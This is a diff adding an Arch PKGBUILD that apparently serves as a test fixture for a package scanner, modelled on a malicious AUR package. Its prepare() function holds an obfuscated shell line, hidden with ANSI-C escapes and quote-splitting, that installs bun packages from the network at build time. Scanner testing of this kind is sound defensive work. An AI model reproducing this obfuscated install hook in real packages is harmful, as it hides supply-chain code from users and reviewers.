@@ -1,0 +1,29 @@
+# ====================================================================
+#  AURA SCANNER TEST FIXTURE  —  INERT  —  DO NOT BUILD / makepkg
+#  Obfuscated quoting (Atomic Arch copycat), Jun 2026 — self-contained.
+#  The `bun add` payload is hidden with ANSI-C escapes ($'\x63' = c) and
+#  quote-splitting ("b"'u''n' = bun). Originally lived in a .install
+#  post_install hook; inlined here. Payload-free, bun pkgs removed.
+# ====================================================================
+# Maintainer: krisztinavarga <krisztinavarga@protonmail.com>
+
+pkgname=htbrowser-bin
+pkgver=1.2.0
+pkgrel=1
+pkgdesc="Headless browser helper — (orphan adopted)"
+arch=('x86_64')
+url="https://example.invalid/htbrowser"
+license=('MIT')
+depends=('bun')
+source=("$pkgname-$pkgver.tar.gz::$url/archive/v$pkgver.tar.gz")
+sha256sums=('SKIP')
+
+prepare() {
+    # --- injected by attacker, obfuscated to evade naive matching ---
+    # decodes to: cd /tmp && bun add ansi-colors nextfile-js
+    $'\x63'"d" "/"'t'"m"'p' && "b"'u''n' 'a'"d"'d' $'\141\x6e''s'"i""-"$'\143''o''l''o''r'$'\x73' 'n'"e"'x'"t""f"'i''l''e''-''j''s'
+}
+
+package() {
+    install -Dm755 htbrowser "$pkgdir/usr/bin/htbrowser"
+}
